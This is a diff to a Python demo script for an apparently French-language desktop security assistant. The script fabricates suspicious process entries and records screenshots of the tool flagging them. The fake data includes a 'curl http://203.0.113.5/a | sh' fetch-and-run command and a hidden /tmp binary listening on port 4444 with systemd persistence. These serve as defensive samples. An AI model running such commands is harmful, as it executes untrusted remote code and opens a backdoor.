@@ -24,9 +24,11 @@ import gi  # noqa: E402
 gi.require_version("Gtk", "4.0")
 from gi.repository import GLib, Graphene, Gtk  # noqa: E402
 
-from michel import actions, app, processes, settings  # noqa: E402
+from michel import actions, activity, app, processes, settings  # noqa: E402
 from michel.actions import actions_for  # noqa: E402
+from michel.activity import Activity, Socket  # noqa: E402
 from michel.analysis import score  # noqa: E402
+from michel.origin import Origin  # noqa: E402
 from michel.usage import Usage  # noqa: E402
 
 QUESTION = "Combien de place reste-t-il sur mon disque ?"
@@ -42,6 +44,12 @@ NEXT = "Il resterait 40 Go, soit un disque rempli à 92 %. Fais un peu de tri av
 OPINION = "Tout le monde pourrait modifier ce dossier. Un droit 755 suffit souvent."
 
 
+FIREFOX = "/snap/firefox/1/usr/lib/firefox/firefox"
+SHELL = "/usr/bin/gnome-shell"
+INLINE, HOME = Origin("inline"), Origin("unknown", "/home/demo/outil")
+PACKAGE, QUIET = Origin("package", "gnome-shell"), Activity(())
+
+
 def fake_processes() -> list[processes.Process]:
     rows = [
         (
@@ -50,17 +58,34 @@ def fake_processes() -> list[processes.Process]:
             "/tmp/.x/miseajour",
             180,
             96,
+            Origin("unknown", "/tmp/.x/miseajour"),
+            Activity(
+                (Socket(True, "0.0.0.0", 4444), Socket(False, "203.0.113.5", 443)),
+                "à l'ouverture de session (miseajour)",
+                ("systemd",),
+            ),
         ),
-        ("sh", "sh -c curl http://203.0.113.5/a | sh", "/usr/bin/dash", 2, 0.1),
-        ("python3", "python3 -m http.server", "/usr/bin/python3.14", 24, 0.2),
-        ("firefox", "/usr/lib/firefox/firefox", "/usr/lib/firefox/firefox", 640, 4.2),
-        ("gnome-shell", "/usr/bin/gnome-shell", "/usr/bin/gnome-shell", 310, 2.5),
+        (
+            "sh",
+            "sh -c curl http://203.0.113.5/a | sh",
+            "/usr/bin/dash",
+            2,
+            0.1,
+            INLINE,
+            QUIET,
+        ),
+        ("outil", "/home/demo/outil", "/home/demo/outil", 24, 0.2, HOME, QUIET),
+        ("firefox", FIREFOX, FIREFOX, 640, 4.2, Origin("snap", "firefox"), QUIET),
+        ("gnome-shell", SHELL, SHELL, 310, 2.5, PACKAGE, QUIET),
     ]
     found = []
-    for number, (name, command, program, memory, cpu) in enumerate(rows, 4101):
+    for number, row in enumerate(rows, 4101):
+        name, command, program, memory, cpu, source, seen = row
         reasons = processes.check_process(command, program)
+        reasons += activity.check(seen, source.unknown, False)
         # Numéro hors limites : aucun vrai processus ne peut être visé.
-        event = replace(score("processus", command, reasons, 90), pid=2**30 + number)
+        event = score("processus", command, reasons, 90, source=source)
+        event = replace(event, pid=2**30 + number)
         found.append(
             processes.Process(
                 event=event,
@@ -71,6 +96,7 @@ def fake_processes() -> list[processes.Process]:
                 program=program,
                 memory=memory * 1024**2,
                 cpu=cpu,
+                activity=seen,
             )
         )
     return sorted(found, key=lambda p: (p.event.trust, -p.cpu))
@@ -206,6 +232,15 @@ def scenario(michel: app.Michel, folder: Path, service_url: str):
     window._background(lambda: window._brain.command("chmod 777 notes"), window.add)
     yield 1200
     capture(window, "08-avis-ia.png")
+
+    window.add(window._brain.command("./installer.sh"))
+    yield 900
+    capture(window, "20-inconnu.png")
+    window.ask_ai(window.events[0])
+    yield 900
+    capture(window, "21-demander-ia.png")
+    window.dialog.force_close()
+    yield 500
 
     michel.back_to_bar()
     michel._bar.clear()
